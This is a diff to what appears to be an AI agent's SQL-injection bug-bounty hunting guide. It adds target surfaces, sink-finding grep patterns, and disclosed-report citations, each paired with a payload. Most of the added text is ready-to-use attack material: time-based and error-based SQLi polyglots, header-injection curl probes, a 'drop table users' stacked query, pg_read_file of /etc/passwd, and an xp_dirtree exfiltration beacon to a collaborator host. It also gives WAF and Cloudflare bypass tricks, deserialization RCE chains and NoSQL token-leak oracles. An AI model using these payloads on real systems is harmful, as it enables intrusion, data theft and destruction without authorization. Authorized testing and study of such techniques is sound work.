@@ -65,6 +65,21 @@ axios.get('/report?from=' + startDate + '&to=' + endDate)
 - `Content-Type: application/json` bodies with nested object parameters
 - Parameters accepting arrays: `param[]=value` or `{"key": {"$gt": ""}}`
 
+**High-yield non-obvious surfaces (proven by disclosed reports):**
+- **HTTP headers, cookies, and path segments** — `User-Agent`, `Referer`, `X-Forwarded-For`, `lang`/`locale` cookies, and URL path segments are concatenated into SQL as often as query params. Analytics/beacon endpoints that persist headers into a DB (stats, referrer logs, visitor tracking) are prime sinks (GSA `csv_to_json` via UA, Acronis `?alert=` via Referer, MTN `lang` cookie, DoD via cookie).
+- **Encoded/transported params** — payloads hidden inside `base64(json)` blobs (Uber China `sctrack.email` unsubscribe `p=` param — Sendcloud pattern), XML-encoded numeric values (Nextcloud WebDAV `oc:limit#text`), JSON blobs inside query strings (intensedebate `?data={"params":{"acctid":...}}`), and serialized ASP.NET postback configs (`__EVENTTARGET` + embedded `extraParams` JSON). Decode then fuzz every inner key — WAFs and scanners can't see them.
+- **Nested/PHP-array parameter names** — `data[account][id]`, `filter[event]`, `group_id[]`-style names survive naive crawlers, WAF param rules, and parser whitelists that key on the bare name. Test the fully-qualified path (`-p 'data[account][id]'`, `-p 'filter[event]'` in sqlmap) and deliver `[]`-suffixed arrays whose elements land raw in `IN (...)` (Valve).
+- **Sort/order/filter/direction params** — `order`, `sort`, `order_by`, `*_order_by_direction`, `ccm_order_by`, `sortdirection`, `limit`, `offset`, `skip`, `take`. Developers assume these are "safe" numeric/whitelist values; they are the most over-trusted params in the class (GitLab MilestoneFinder `reorder`, Concrete5, Valve `Sort=` in ColdFusion).
+- **Login forms and OAuth/token endpoints** — username/phone/`refresh_token` fields. Login-page SQLi is the highest-density surface and the canonical `0'XOR(if(now()=sysdate(),sleep(N),0))XOR'Z` primitive dominates it (Acronis login, Informatica `/api/v1/token`, futexpert signin).
+- **Admin/dev tools running raw SQL** — `EXPLAIN ANALYZE`, `queryRaw`, report-builder and data-check operators (Apache Airflow `SQLColumnCheckOperator`), analytics admin APIs with `search`/`filter`/`sort` params (Acronis admin API, WooCommerce reports, Revive Adserver admin-search). These run with DB superuser credentials.
+- **Third-party beacons and addons** — analytics pixels loaded on 1st-party pages (agilecrm `addstats` loaded by rocket.chat), WordPress plugins, CMS extensions. Out-of-scope assets holding in-scope data.
+- **Mobile ContentProviders** — exported Android `content://` providers accept attacker-controlled projection/selection strings fed raw into SQLite (Nextcloud, Mail.ru). Run `drozer scanner.provider.injection` on every exported provider; test projection AND selection args.
+- **GraphQL resolver args** — query-string params reaching a resolver that feeds raw SQL (`embedded_submission_form_uuid` on `hackerone.com/graphql`). Audit resolver arg→SQL flows, not just the body.
+- **ArcGIS REST services** — `/arcgis/rest/services/.../MapServer/N/query?where=` is a whole class of exposed GIS endpoints that splice the `where`, `havingClause`, `orderByFields`, and `outStatistics` params into SQL. `1=1` returns every record; `where` accepts full SQL. Probe any exposed MapServer/FeatureServer `query` endpoint (often unauthenticated).
+- **DWR (Direct Web Remoting) endpoints** — Java apps expose `/dwr/exec/ClassName.method?callCount=1&c0-param0=string:1` typed-parameter calls; the `c0-param0` value is user input passed to the remote method with no layer between it and the SQL. The `string:1` type prefix is the tell. Mark `c0-param0` with an asterisk for sqlmap (`...c0-param0=string:1*`).
+- **Oracle APEX `/pls/apex/f?` endpoints** — the APEX `f` procedure passes a user-controlled value as bind `:1` used in arbitrary SQL. Unauthenticated `GET /pls/apex/f?<value>` — a `)` closes the call, `;` enables stacked PL/SQL, and `OWA_UTIL.CELLSPRINT(:1)` prints subquery output into the page (Informatica ×2). Signature: `f?');PROC(:1);--=SELECT...`. Always probe alternate ports/hosts with the same path — APEX bind injection ships unpatched across a fleet.
+- **Request-logging machinery** — 404 error loggers, referrer/visitor trackers that persist the raw URL path, IP, host, or `Referer` into a log table via string concatenation. A 404 page printing `INSERT INTO ... VALUES (...)` is a dead giveaway; the payload lands in the DB through a URL nobody sanitizes (MODx `error_404_logger`). Test URL paths, IP headers, and `Referer` on every logging endpoint.
+
 ---
 
 ## Step-by-Step Hunting Methodology
@@ -187,6 +202,10 @@ grep -r "query\s*+=" src/
 grep -r "WHERE.*\+" src/
 grep -r "\.find({" src/ | grep -v "sanitize\|escape"
 grep -rE "db\.query\(.*\+" src/
+# Raw-SQL / ORM-raw sinks that reintroduce SQLi despite an ORM
+grep -rnE "queryRaw|\.raw\(|rawQuery|execute\(.*sql|EXPLAIN" src/
+# ORM clause builders fed dictionary keys (Django Q **dict, TypeORM where obj)
+grep -rnE "Q\(\*\*|where\s*=|reorder\(|order_by.*params|\[.*order.*\]" src/ | grep -v "escape\|sanitize"
 ```
 
 **curl time-based detection:**
@@ -207,6 +226,121 @@ curl -o /dev/null -s -w "%{time_total}\n" "https://target.com/search?q=test' AND
 §1§,§1§
 §1§,§1§,§1§
 §1§,§1§,§1§,§1§
+```
+
+**Report-proven blind primitives (recur across disclosed H1 reports):**
+
+*The canonical login-form time-based polyglot* — self-balancing quote wrapper that works in `'...'`, `"..."`, and comment contexts in one shot; survives naive fixes (Acronis, futexpert, Informatica, DoD, GSA):
+```sql
+0'XOR(if(now()=sysdate(),sleep(N),0))XOR'Z
+if(now()=sysdate(),sleep(N),0)/*'XOR(if(now()=sysdate(),sleep(N),0))OR'"XOR(if(now()=sysdate(),sleep(N),0))OR"*/
+```
+
+*The no-space string-concat sleep wrapper* (MySQL `+` concat in quoted strings) — fires where a bare function call won't parse:
+```sql
+'+(select*from(select(sleep(N)))a)+'
+```
+
+*The bare conditional-SLEEP wrapper* (MySQL; works when only the value is quoted and the app appends its own closing quote):
+```sql
+1'-IF(1=1,SLEEP(N),0) AND group_id='1
+-- also doubles as version fingerprint: IF(MID(VERSION(),1,1)='5',SLEEP(N),0)
+```
+
+*The quote-balanced boolean tail-closer* — survives apps that append their own closing quote; no comment syntax needed:
+```sql
+-1' OR 3*2*1=6 AND 000159=000159
+... or 'RANDOM'='
+' or '1'=='1      (SQLite/non-PHP `==` dialect fingerprint)
+```
+
+*The subquery-in-subquery SLEEP wrapper* (most portable across DBs, sqlmap's signature):
+```sql
+AND (SELECT N FROM (SELECT(SLEEP(N)))alias) AND 'x'='x
+AND (SELECT 9612 FROM (SELECT(SLEEP(5)))xSGk) OR 'CPXv'='aouS
+```
+
+*Numeric-context splicing with comment-spaces* — for params where spaces are filtered (charset-limited, WAF):
+```sql
+51-CASE/**/WHEN(LENGTH(version())=10)THEN(SLEEP(6*1))END
+/*!50000union*/       (versioned-comment keyword smuggling, works cross-dialect)
+```
+
+*Header/cookie injection probes* — inject into values that get persisted into the DB:
+```bash
+curl -H "User-Agent: Mozilla/5.0'XOR(if(now()=sysdate(),sleep(25),0))OR'" https://target/
+curl -H "Referer: '+(select*from(select(sleep(6*6)))a" https://target/
+curl -H "Cookie: lang=en'" https://target/
+curl -H "X-Forwarded-For: '" https://target/
+```
+
+*Oracle-specific blind oracles* (when classic error strings don't apply):
+```sql
+-- division-by-zero oracle (avoids forbidden = ; < > | chars)
+21,19) AND (SELECT 1/(CASE WHEN SYS_CONTEXT('USERENV','DB_NAME') LIKE 'A%' THEN 0 ELSE 1 END) FROM dual) IS NOT NULL --
+-- cast-as-date error reflection (Postgres too)
+' OR(cast(version as date))LIKE'A
+-- error-based XPATH / EXTRACTVALUE one-shot extraction
+'and extractvalue(1,concat(char(126),(select database())))and'
+'or(extractvalue(rand(),concat(0x3a,(select+user()))))=1--%20aa
+'and updatexml(null,concat(0x0a,version()),null)-- -@hackerone.mil
+--   (updatexml = EXTRACTVALUE's MySQL sibling; reflects subquery arg in the error)
+-- GROUP BY ... FLOOR(RAND()) HAVING error oracle
+' and 1 or 1 GROUP BY CONCAT_WS(0x3a,VERSION(),FLOOR(RAND(0)*2)) HAVING MIN(0) OR 1 -- -
+-- MSSQL fingerprint via bitwise-or + global var (bypasses WAF that blocks OR 1=1)
+31002/**/|/**/@@LANGID
+-- Oracle quote-parity oracle (non-destructive proof, no sleep needed):
+app_id='   → ORA-01756: quoted string not properly terminated
+app_id=''  → ORA-01722: invalid number   (odd/even apostrophe parity)
+-- HSQLDB (Java embedded DB): needs long sleeps + high risk; sqlmap default level misses it
+--   --dbms=HSQLDB --level=5 --risk=3 --tamper=between,bluecoat --time-sec=65 --no-cast
+```
+*Out-of-band exfiltration (blind with no visible oracle):*
+```sql
+-- MSSQL UNC-path beacon via xp_dirtree → Burp Collaborator (DNS + SMB hash capture)
+';declare @q varchar(99);set @q='\\<collaborator>/random'; exec master.dbo.xp_dirtree @q;--
+-- use when time/boolean channels are blocked but the DB user can reach the network
+```
+
+*ORDER BY / LIMIT / OFFSET injection* — the sink where parameterization is skipped because "columns can't be bound":
+```sql
+-- ORDER BY alias/expression injection
+(CASE SUBSTR((SELECT email FROM users WHERE username='x'),1,1) WHEN 'a' THEN 1 ELSE 2 END)
+-- ORDER BY column-count oracle (find column count with no UNION): ORDER BY 1 TRUE vs ORDER BY 2 FALSE
+--   (uzbey /rotate-image?fid=N+and+1=1+order+by+1-- ; +and+1=1+order+by+2-- → redirect differential)
+-- stacked after LIMIT/OFFSET (numeric-by-contract, never escape checked)
+.limit('1; drop table users')    -- npm `sql` builder
+-- sort-direction param with stacked subquery
+fSearchDefaultSortDirection=desc,(select*from(select(sleep(30)))a)
+```
+
+*Oracle APEX bind-injection primitive* — the `f` procedure hands user input to bind `:1` in arbitrary SQL; `)` closes the call, `;` enables stacked PL/SQL, `OWA_UTIL.CELLSPRINT` prints subquery rows into the page. Detection is a quote-parity on the path value (`f?1'=1` 500 vs `f?1''=1` 404):
+```sql
+-- GET /pls/apex/f?);OWA_UTIL.CELLSPRINT(:1);--=SELECT+banner+FROM+v$version
+-- GET /pls/apex/f?);OWA_UTIL.CELLSPRINT(:1);--=SELECT+USERNAME+FROM+ALL_USERS
+-- GET /pls/apex/f?);OWA_UTIL.CELLSPRINT(:1);--=select+SYS_CONTEXT('USERENV','HOST',15) FROM dual
+```
+
+*ORM / framework alias-identifier injection* (Django `Q` connector, alias keys, TypeORM object keys, PDO placeholder keys):
+```python
+# Django Q object _connector via **dict unpacking
+{"username": "nonexistent", "_connector": ") OR 1=1 OR ("}
+# Django FilteredRelation / annotate alias key
+user_data = "author_join2\""
+# Django PostgreSQL dollar-quote escape
+user_data = "$a$,$b$,$c$,(1)from(select(1)id,(pg_read_file($$/etc/passwd$$))title,...)filtered_relation_book"
+# TypeORM object-key column injection
+where["age=25 OR 25="] = 25
+# PDO placeholder-key injection (Drupal CVE-2014-3704)
+array(':name'=>array('test) -- ' => 'user1','test' => 'user2'))
+```
+
+*NoSQL / object operator injection* — the `$regex` blind-exfil primitive:
+```javascript
+// token/ref bruteforce char-by-char via regex oracle (Rocket.Chat CVE-2021-22911)
+{"token": {"$regex": "^A"}}
+// arbitrary-JS field oracle on docs
+{"$where": "this.roles.includes('admin') && /^A/.test(this.services.password.reset.token)"}
 ```
 
 ---
@@ -230,6 +364,20 @@ curl -o /dev/null -s -w "%{time_total}\n" "https://target.com/search?q=test' AND
 8. **Insufficient escaping of ORDER BY / GROUP BY** — These clauses cannot use bound parameters, so developers escape manually (and often incorrectly).
 
 9. **HTTP header and non-obvious inputs** — `User-Agent`, `Referer`, `X-Forwarded-For` stored in DB without sanitization, assuming they're "trusted" server-side values.
+
+10. **Encoded transport hides the sink** — payloads embedded in `base64(json)`, XML node values, JSON-in-query-string blobs, and serialized postback configs (ASP.NET `__EVENTARGUMENT`). The server decodes then interpolates the inner value raw; WAFs and scanners only see the encoding (Uber Sendcloud `p=` param, Nextcloud WebDAV `oc:limit`, intensedebate JSON).
+
+11. **ORM raw-query and clause-builder misuse** — `prisma.queryRaw()`, `EXPLAIN ANALYZE` tools, `reorder(params[:order])`, `order_by(user_column)`, `implode(", ", $array)` into `IN (...)`, and `prepare()` calls whose placeholder semantics (array args, `%s`) don't match the input type. The ORM was not bypassed because of a flaw — it was used in a raw mode that skips parameterization entirely (HackerOne `EXPLAIN` tool, GitLab MilestoneFinder, ImpressCMS).
+
+12. **Dictionary/alias key injection into ORM structure** — Django `Q(**user_dict)`, `FilteredRelation`/`annotate` alias keys, TypeORM `where` object keys, PDO placeholder names derived from array keys. Sanitizing *values* but not *identifiers/keys/connectors* defeats prepared statements (CVE-2014-3704, CVE-2024-42005, CVE-2025-57833).
+
+13. **LIMIT/OFFSET/ORDER BY treated as safe numerics** — pagination and sorting values interpolated raw because "they're just numbers/sort columns" (`1; drop table users` after LIMIT, `desc,(select*from(select(sleep(30)))a)` in a sort-direction param). Nothing should be concatenated; `limit`/`offset` must be cast and order columns allowlisted.
+
+14. **Client-side-only validation** — `maxlength="9"` on an SSN field, "numeric" config settings, and admin-supplied config values spliced into SQL later (second-order config injection, Serendipity `fetchLimit`). The form field is checked but the backend concatenates regardless.
+
+15. **WAF bypass via dialect mismatch** — signature-based rules (e.g., AWS ManagedRulesSQLiRuleSet) normalize SQL differently than the DB parser; boolean/arithmetic mutations (`||`, `&&`, `<=>`, `1-1`, `IFNULL`), versioned comments (`/*!50000union*/`), and cross-dialect payloads (MySQL comments against MSSQL) sail through. WAFs are bypassed at the grammar level, not just the encoding level.
+
+16. **Third-party and supply-chain sinks** — analytics beacons (agilecrm `addstats`), WordPress/CMS plugins, and npm libraries that build SQL via string concat (`query-mysql`, `sql`, `typeorm` escape short-circuits, `untitled-model`) ship injectable queries into every app that uses them.
 
 ---
 
@@ -303,6 +451,29 @@ Transfer-Encoding: chunked
 (split payload across chunks to evade WAF reassembly)
 ```
 
+*Grammar/parser-discrepancy bypass (AWS WAF and signature WAFs):*
+- Signature rules parse SQL differently than the DB. Statement-terminate with `;`, then use boolean/arithmetic mutations the rule-set doesn't recognize:
+```sql
+alice' || '1' ; && 1<=>0 && 1-1 && 1<=>1 && 1#
+alice' && 1 ; && IFNULL(1,0) || 1<=>0--
+```
+- The classic `alice' OR 1=1--` gets 403-blocked; the mutations above return all rows. Test with a WAF AND a real DB in the loop.
+- `/**/` comment replaces every space on charset-limited inputs (space-rejecting filters): `usr='/**/or/**/lastName!='` still parses.
+
+*Cross-dialect keyword smuggling:*
+- MySQL versioned comments `/*!50000union*/` work even against MSSQL when the filter only expects MySQL conventions (`/GVDA1'+/%2f*!50000union*%2f+SELECT+@@version--+-`).
+- MSSQL `|` (bitwise OR) + `@@GLOBALVAR` fingerprint bypasses `OR 1=1` rules: `Customwho=31002/**/|/**/@@LANGID`.
+
+*Dialect fingerprinting before exploitation:* choose the encoding each DBMS requires and see which errors — Oracle `||`+`CHR()`, MySQL `CHAR()`, MSSQL `+` (Starbucks format-path ORDER BY case).
+
+*Origin-IP / host-header bypass:* WAF protections (Cloudflare) are irrelevant when you hit the real origin directly — hunt origin IPs via DNS history, certs, censys, then swap `Host:` headers to reach virtual-host-only DB admin consoles (PgHero, Grafana).
+
+*Character-blacklist oracle bypass:* when `= ; < > |` are blocked, use `LIKE` + `FROM dual` subselects and division-by-zero: `1/(CASE WHEN SYS_CONTEXT('USERENV','DB_NAME') LIKE 'A%' THEN 0 ELSE 1 END)`.
+
+*Proportional-delay proof:* use arithmetic inside `sleep()` (`sleep(5*5)`, `sleep(6*6-30)`) — the delay magnitude proves the expression is evaluated live, silencing false-positive challenges.
+
+*Regression testing:* after a "resolved" finding, re-test with a different payload family — `AND SLEEP` → `0'XOR(if(now()=sysdate(),sleep(N),0))XOR'Z` — and on sibling endpoints/params (Acronis WP-login, Acronis login, MTN siblings). Incomplete patches are the rule, not the exception.
+
 ---
 
 ## Gate 0 Validation
@@ -350,11 +521,20 @@ A company's marketing site ran WordPress with the Huge IT Video Gallery plugin. 
 **Scenario C — Authenticated Internal Tool Exposed Externally (Airflow pattern)**
 Apache Airflow's web interface, deployed for workflow orchestration and accessible to authenticated users, contained SQL injection in a filter/search parameter within the admin UI. Because Airflow often runs with database superuser credentials (it needs to manage its own metadata DB), exploitation by any authenticated user — including low-privilege accounts — could lead to full database read/write access and potentially OS-level command execution via `COPY TO/FROM` or similar DB features. The lesson: "authenticated-only" does not mean "safe" — internal tools have weak authorization models and often over-privileged DB connections.
 
+**Scenario D — Raw-SQL Tool → Transaction Escape → Deserialization RCE (HackerOne EXPLAIN ANALYZE)**
+An internal `EXPLAIN (ANALYZE)` SQL tool wrapped its query in a `requires_new` transaction believing that contained damage. The attacker terminated the query with `; ROLLBACK; INSERT INTO user_versions ...` to escape the transaction and persist a poisoned paper_trail row containing a YAML object blob; a separate admin view later `reify`'d that row, deserializing the YAML and executing arbitrary Ruby (`Kernel:system`) — proof via `sleep 600`. Lesson: wrapping raw SQL in a transaction is not a control if the query itself can `ROLLBACK` out of it and store attacker-controlled objects that hit a deserialization sink later (second-order SQLi → RCE). The same second-order pattern applies to any DB-stored value later unpickled (`pickle`) or YAML-loaded (Liberapay SQLi → pickle `posix.system` RCE).
+
+**Scenario E — SQLi Behind a Signature WAF (AWS ManagedRules bypass)**
+A Flask/MySQL API behind `AWSManagedRulesSQLiRuleSet` blocked the textbook `alice' OR 1=1--` but returned all rows for `alice' || '1' ; && 1<=>0 && 1-1 && 1<=>1 && 1#`. The rule-set's parser normalizes SQL differently than MySQL 8 evaluates it, so grammar-level mutations — statement termination, arithmetic truth values, `<=>` comparison — silently bypass. Lesson: WAF bypass is a first-class skill, not an afterthought; when a signature WAF 403s your classic payload, switch dialect, not just encoding.
+
+**Scenario F — Mobile ContentProvider Projection Injection (Nextcloud Android)**
+An exported `content://org.nextcloud/file` provider only applied its projection whitelist on the `ROOT_DIRECTORY` URI branch; other branches passed caller-supplied projection strings raw into SQLite. `--projection "* from ocshares --"` dumped the file-sharing table including `token` and `owner_share`, enabling forging authenticated share URLs and full `filelist.db` disclosure. Lesson: mobile attack surface is in scope — projection/selection injection is the mobile analogue of a GET parameter, and per-branch whitelist enforcement is only as good as the un-whitelisted branches.
+
 ---
 
-## Disclosed Report Citations (Backfill +4 — 2021-2024)
+## Disclosed Report Citations (Backfill +34 — 2016-2025)
 
-The following real, verified bug-bounty / CVE / coordinated-disclosure cases extend this skill with **modern** (2021-2024) examples emphasising NoSQL and ORM-bypass — the two SQLi families most under-represented in older bundles.
+The following real, verified bug-bounty / CVE / coordinated-disclosure cases extend this skill with **modern** (2016-2025) examples emphasising NoSQL and ORM-bypass — the two SQLi families most under-represented in older bundles.
 
 9. **Rocket.Chat — Pre-auth blind NoSQL injection in `getPasswordPolicy` (CVE-2021-22911)** ([H1 #1130721](https://hackerone.com/reports/1130721) · [Sonar writeup](https://www.sonarsource.com/blog/nosql-injections-in-rocket-chat/))
     - Subclass: NoSQL injection (MongoDB `$regex` operator) — pre-auth
@@ -380,6 +560,114 @@ The following real, verified bug-bounty / CVE / coordinated-disclosure cases ext
     - Root cause: invite-code lookup built a raw SQL string against the proxy's Postgres DB; developers assumed the code was short/opaque and skipped parameter binding
     - Year: 2023 — Mozilla H1 bounty (amount redacted in disclosure)
 
+13. **Starbucks — SQLi extracting the entire enterprise accounting/payroll database** ([H1 #531051](https://hackerone.com/reports/531051))
+    - Subclass: full-database exfiltration; highest-upvoted SQLi report ever (793 upvotes)
+    - Payload: time/error-based blind enumeration (`sqlmap --dbms` custom tamper set) over a legacy endpoint that returned only row-count/status deltas
+    - Root cause: legacy intranet-tier endpoints exposed without parameterization; DB user over-privileged (DBA-level read)
+    - Impact: accounting, financial, and payroll records for the enterprise — the canonical "SQLi is a data-company-critical" case. Year: 2019.
+
+14. **Valve — SQLi in `report_xml.php` via `countryFilter[]` array param** ([H1 #383127](https://hackerone.com/reports/383127)) — $25,000
+    - Subclass: PHP array-parameter injection → union-based extraction
+    - Payload: `countryFilter[]` delivered as an array whose elements were spliced into an `IN (...)` clause without per-element quoting (`'OR 1=1'`-style element closes the string, rest is SQL)
+    - Root cause: the `[]`-suffixed param bypassed scalar sanitization helpers; array values were imploded raw into the query
+    - Year: 2018 — biggest single SQLi payout in the dataset; array-vs-scalar type confusion at the sanitizer boundary.
+
+15. **GSA — User-Agent header time-based SQLi on `labs.data.gov/dashboard/datagov/csv_to_json`** ([H1 #297478](https://hackerone.com/reports/297478)) — 698 upvotes
+    - Subclass: header-injection time-based blind (the "first" canonical UA-SQLi)
+    - Payload: `User-Agent: ...Chrome/55.0.2883.87'XOR(if(now()=sysdate(),sleep(5*5),0))OR'` — arithmetic delay proves live evaluation
+    - Root cause: CSV-to-JSON converter logged the requesting UA into a DB query. Lesson: header-based injection needs no parameter reflection.
+    - Year: 2018 — GSA bounty program.
+
+16. **Mail.ru — Time-based SQLi on `city-mobil.ru` taxi platform** ([H1 #868436](https://hackerone.com/reports/868436)) — $15,000
+    - Subclass: time-based blind across a whole regional platform (siblings: #881901 fleet, $10,000)
+    - Payload: classic `AND (SELECT N FROM (SELECT(SLEEP(N)))x)` + `0'XOR(if(now()=sysdate(),sleep(N),0))XOR'Z` login-form variants
+    - Impact: one shared vulnerable component across many subdomains = systemic bug, not independent issues. Year: 2020.
+
+17. **Razer — SQLi bypassing payment signature validation (`api.easy2pay.co`)** ([H1 #894325](https://hackerone.com/reports/894325)) — $4,000
+    - Subclass: SQLi behind an HMAC/signature gate — the signature checked *inputs*, not the *query*
+    - Payload: `TransID` param injected with the valid signature intact; signature validation passed, then the concatenated value hit the DB (`#` comment closes)
+    - Lesson: signature/whitelist gates protect the request, not the query builder — always fuzz post-auth-gate params. Year: 2020 (sibling IP-whitelist bypass #894329).
+
+18. **QIWI — SQLi → RCE on `contactws.contact-sys.com`** ([H1 #816254](https://hackerone.com/reports/816254)) — 475 upvotes
+    - Subclass: SQLi directly to remote code execution (family: #816086, #816560, #1104111, #1104120 — same ERP, five separate RCE sinks)
+    - Payload: stacked-query injection into `TScenObject` action `ScenObjects` param; escalated via MSSQL/Postgres privileged DB user
+    - Lesson: ERP/back-office services with stacked-query support and DBA credentials turn SQLi into immediate RCE. Year: 2020.
+
+19. **HackerOne — PostgreSQL stacked-query SQLi in GraphQL via `embedded_submission_form_uuid`** ([H1 #435066](https://hackerone.com/reports/435066))
+    - Subclass: GraphQL resolver arg → raw SQL; stacked queries on Postgres
+    - Payload: `POST /graphql?embedded_submission_form_uuid=1';SELECT 1;SELECT pg_sleep(30);--'` — the *query-string* param, not the body, fed the resolver's SQL
+    - Lesson: audit resolver arg→SQL flows including URL params; platforms themselves ship this bug class. Year: 2019.
+
+20. **Uber — base64-encoded JSON SQLi in email-tracking unsubscribe link** ([H1 #150156](https://hackerone.com/reports/150156)) — $4,000
+    - Subclass: encoded-transport injection (Sendcloud `sendcloud_w@...`)
+    - Payload: `p=` param was `base64({"user_id":"5755 and sleep(12)=1",...})`; decode → fuzz inner `user_id` → `mid(user(),%d,1)='%c'#` char dump
+    - Lesson: always decode-then-fuzz encoded params; the inner JSON keys are the real attack surface. Year: 2016.
+
+21. **GitLab — `MilestonesFinder#order` blind SQLi via `reorder(params[:order])`** ([H1 #298176](https://hackerone.com/reports/298176)) — $2,000
+    - Subclass: ORM `reorder`/`order_by` injection with a **row-ordering oracle** (no timing, no error)
+    - Payload: `?order=(CASE SUBSTR((SELECT email FROM users WHERE username='x'),1,1) WHEN 'a' THEN (CASE id WHEN 429944 THEN 2 ELSE 1 END) ELSE 1 END)` — swapped sort order toggles which row sorts first = covert data channel
+    - Root cause: `order` param passed straight to `items.reorder(...)`; Rails orders columns as raw SQL by design. Year: 2018.
+
+22. **HackerOne — `EXPLAIN ANALYZE` tool SQLi → YAML-deserialization RCE** ([H1 #1663299](https://hackerone.com/reports/1663299))
+    - Subclass: second-order SQLi + deserialization chain (transaction-escape primitive)
+    - Payload: `SELECT 1; ROLLBACK; INSERT INTO user_versions (...) VALUES ('...','---\n... !ruby/object:Gem::Installer ... method_id: :system, git_set: sleep 600 ...') ; --` — escapes the `requires_new` transaction, persists a poisoned paper_trail row, later `reify` triggers YAML gadgets → `Kernel:system`
+    - Lesson: wrapping raw SQL in a transaction is not a control when the query itself can `ROLLBACK` out and store attacker-controlled objects that later deserialize. Year: 2021.
+
+23. **Liberapay — SQLi escalation to RCE via unsafe `pickle` deserialization** ([H1 #361341](https://hackerone.com/reports/361341))
+    - Subclass: second-order deserialization chain (SQLi/DB-write → pickle RCE)
+    - Payload: `UPDATE notifications SET context = E'\\x80...posix.system(\\'sleep 50000\\')...'` — a pickle blob in a DB-stored column, later `deserialize()`d on render
+    - Lesson: any DB-write primitive (SQLi, config write) becomes full RCE at an unpickling sink. Year: 2018.
+
+24. **AWS WAF — ManagedRules SQLiRuleSet grammar bypass** ([H1 #3591725](https://hackerone.com/reports/3591725))
+    - Subclass: WAF parser-discrepancy bypass (Flask/MySQL behind AWS WAF)
+    - Payload: `alice' || '1' ; && 1<=>0 && 1-1 && 1<=>1 && 1#` — classic `OR 1=1` blocked, mutations returned all rows
+    - Lesson: signature WAFs parse SQL differently than the DB; bypass at the grammar level, not just encoding. Year: 2024.
+
+25. **Nextcloud — Android ContentProvider projection injection** ([H1 #291764](https://hackerone.com/reports/291764), sibling #518669)
+    - Subclass: mobile ContentProvider SQLi (SQLite)
+    - Payload: `--projection "* FROM ocshares;--"` — attacker-controlled projection string fed raw into `SELECT` → leaked share tokens, forged authenticated share URLs
+    - Lesson: mobile providers are in-scope SQLi surface; per-URI-branch whitelists are only as good as the branches that enforce them. Year: 2018.
+
+26. **Rocket.Chat — post-auth `$where` injection in `users.list`** ([H1 #1130874](https://hackerone.com/reports/1130874), sibling pre-auth #1130721 / CVE-2021-22911)
+    - Subclass: NoSQL operator injection (arbitrary-JS oracle)
+    - Payload: `query={"$where":"this.roles.includes('admin') && /^A/.test(this.services.password.reset.token)"}` — regex oracle over any field of any doc
+    - Impact: leaked email, bcrypt hash, reset token → admin takeover → webhook script RCE. Year: 2021.
+
+27. **Informatica — Oracle APEX bind injection on `/pls/apex/f?`** ([H1 #178057](https://hackerone.com/reports/178057), sibling #178632 on `afocusp.informatica.com:37777`)
+    - Subclass: Oracle APEX `f` procedure bind `:1` → stacked PL/SQL → page-embedded data dump
+    - Payload: `GET /pls/apex/f?);OWA_UTIL.CELLSPRINT(:1);--=SELECT+banner+FROM+v$version` — `)` closes the bind call, `;` enables stacked PL/SQL, `OWA_UTIL.CELLSPRINT` prints subquery rows into the page (unauthenticated)
+    - Lesson: the APEX `f` endpoint is a notorious unauthenticated data-dump/RCE primitive; same bug ships on every host running the patched-out date — test sibling ports/hosts (`afocusp.informatica.com:37777`). Detection: quote-parity `f?1'=1` (500) vs `f?1''=1` (404). Year: 2016.
+
+28. **Khan Academy — MODx 404 error-logger stacked INSERT SQLi + reflected XSS** ([H1 #31023](https://hackerone.com/reports/31023))
+    - Subclass: second-order request-logging sink (stacked INSERT into `error_404_logger`), chained with error-page XSS
+    - Payload: `GET /Campin/qsdqsd',(commands here),1,1,1)#` — unsanitized URL path spliced into a logging `INSERT INTO error_404_logger ... VALUES (...)`
+    - Lesson: request-logging machinery (404 loggers, referrer/visitor trackers) is a prime second-order sink — the payload lands in the DB through a URL nobody sanitizes; a 404 page printing `INSERT INTO ... VALUES (...)` is a dead giveaway. Year: 2016.
+
+29. **US Navy — HSQLDB time-based blind, bluecoat/between tamper** ([H1 #197755](https://hackerone.com/reports/197755))
+    - Subclass: rare-DBMS blind (HSQLDB Java embedded DB)
+    - Payload: `sqlmap --dbms=HSQLDB --level=5 --risk=3 --tamper=between,bluecoat --time-sec=65 --no-cast` on `display.asp?story_id=`, `listStories.asp?x=`, `viewVideo.asp?t=`
+    - Lesson: HSQLDB needs long sleep and high risk level — default sqlmap level misses it. `.asp` classic-ASP surfaces with integer params run the gamut of DB backends. Year: 2016.
+
+30. **US DoD — `pg_sleep` path-param injection on classic ASP** ([H1 #242882](https://hackerone.com/reports/242882))
+    - Subclass: time-based blind (Postgres) on a path-adjacent `.asp` param
+    - Payload: `GET /viewVideo.asp?t=pg_sleep(__30__)--` → 15000ms vs 240ms baseline
+    - Lesson: an `.asp` page over Postgres is an unexpected stack; `pg_sleep(N)--` in a numeric param is a 3-second confirmation. Year: 2021.
+
+31. **MSSQL file-transfer upload `from` param — OOB exfil via `xp_dirtree`** ([H1 #272506](https://hackerone.com/reports/272506))
+    - Subclass: out-of-band SQLi (UNC-path beacon → Collaborator)
+    - Payload: `';declare @q varchar(99);set @q='\\<collaborator>/random'; exec master.dbo.xp_dirtree @q;--` in `POST /FileTransfer/Upload` `from` field
+    - Lesson: when time/boolean channels are dead but the DB user reaches the network, `xp_dirtree` (MSSQL) beacons to your collaborator for DNS/SMB-hash capture — file-read primitive without `xp_cmdshell`. Year: 2018.
+
+32. **ArcGIS MapServer `where` param returns full dataset** ([H1 #2433970](https://hackerone.com/reports/2433970))
+    - Subclass: GIS REST-API SQLi (unauthenticated `query?where=`)
+    - Payload: `GET /arcgis/rest/services/Data/.../MapServer/1/query?where=1=1...&f=html` → all DB records; `where` accepts full SQL
+    - Lesson: ArcGIS/ESRI REST endpoints are a huge overlooked class — `where`, `havingClause`, `orderByFields`, `outStatistics` all feed SQL. Year: 2021.
+
+33. **Rocket.Chat — livechat NoSQLi chain: `loginByToken` + `loadHistory`** ([H1 #2580062](https://hackerone.com/reports/2580062))
+    - Subclass: NoSQLi chain (pre-auth `$regex` token oracle → authenticated history read)
+    - Payload: `livechat:loginByToken` with `token={"$regex":"^..."}` to leak a visitor token character-by-character, then replay `livechat:loadHistory` with the known token to read livechat message history
+    - Lesson: two "low-severity" NoSQLi on separate methods chain into a full data leak; always map `$regex` oracle + state-replay pairs. Year: 2024 (same family as #1130721/#1130874).
+
 ---
 
 ## Validation Subagent
@@ -395,7 +683,10 @@ This gate prevents false positives, hallucinated impact, and non-reproducible fi
 
 ## Related Skills & Chains
 
